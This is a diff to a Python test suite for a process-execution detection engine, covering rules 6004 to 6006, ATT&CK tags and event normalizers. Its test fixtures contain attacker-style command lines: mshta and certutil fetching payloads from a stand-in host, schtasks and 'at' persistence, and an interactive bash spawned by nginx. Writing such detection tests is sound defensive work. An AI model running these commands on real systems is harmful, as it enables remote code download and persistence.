@@ -47,6 +47,8 @@ def test_execution_rules_validate_and_hot_reload(tmp_path):
         assert rule.status == "stable" and rule.mitre_tactic_id == "TA0002"
         assert rule.level and rule.references and rule.detection and rule.falsepositives
         assert UUID(rule.id).version == 4
+    scheduled_task = next(rule for rule in initial if rule.rule_id == "6006")
+    assert {"attack.t1053.005", "attack.t1053.002"} <= set(scheduled_task.tags)
 
     import asyncio
 
@@ -85,6 +87,12 @@ async def test_rule_6004_parent_user_and_child_process_patterns(redis_store):
     for fields in cases:
         alerts = await detection.evaluate(event(**fields))
         assert any(alert.rule_id == "6004" and alert.severity == 15 for alert in alerts)
+    benign_shell_name = await detection.evaluate(event(**{
+        "process.parent_name": "php-fpm",
+        "process.name": "fish",
+        "process.command_line": "fish -c 'echo ok'",
+    }))
+    assert not any(alert.rule_id == "6004" for alert in benign_shell_name)
 
 
 @pytest.mark.asyncio
@@ -94,7 +102,7 @@ async def test_rules_6005_and_6006_windows_and_scheduler_patterns(redis_store):
         ("6005", {"process.name": "mshta.exe", "process.command_line": "mshta.exe http://example.invalid/payload.hta"}),
         ("6005", {"process.name": "certutil.exe", "process.command_line": "certutil.exe -urlcache -split -f http://example.invalid/file"}),
         ("6006", {"process.name": "schtasks.exe", "process.command_line": "schtasks.exe /create /tn Updater /tr updater.exe"}),
-        ("6006", {"process.name": "at", "process.command_line": "at now"}),
+        ("6006", {"process.name": "at", "process.command_line": "at now + 1 minute"}),
     ]
     for rule_id, fields in cases:
         alerts = await detection.evaluate(event(**fields))
@@ -114,9 +122,10 @@ def test_process_normalizers_keep_execution_fields():
     assert sysmon.process.parent_name.endswith("w3wp.exe")
     assert sysmon.process.command_line == "cmd.exe /c whoami"
 
-    audit = decode_event('type=EXECVE msg=audit(1.0:2): argc=2 a0="bash" a1="-i" ppid=123 comm="bash" exe="/bin/bash"')
+    audit = decode_event('type=EXECVE msg=audit(1.0:2): argc=2 a0="bash" a1="-i" ppid=123 comm="bash" parent_comm="nginx" exe="/bin/bash"')
     assert audit.process.name == "bash" and audit.process.executable == "/bin/bash"
-    assert audit.process.parent_pid == "123" and audit.process.command_line == "bash -i"
+    assert audit.process.parent_pid == "123" and audit.process.parent_name == "nginx"
+    assert audit.process.command_line == "bash -i"
 
     powershell = decode_event({"EventID": "4104", "ScriptBlockText": "PowerShell -EncodedCommand SQBFAFgA...", "Computer": "ws01"})
     assert powershell.process.name == "powershell.exe"
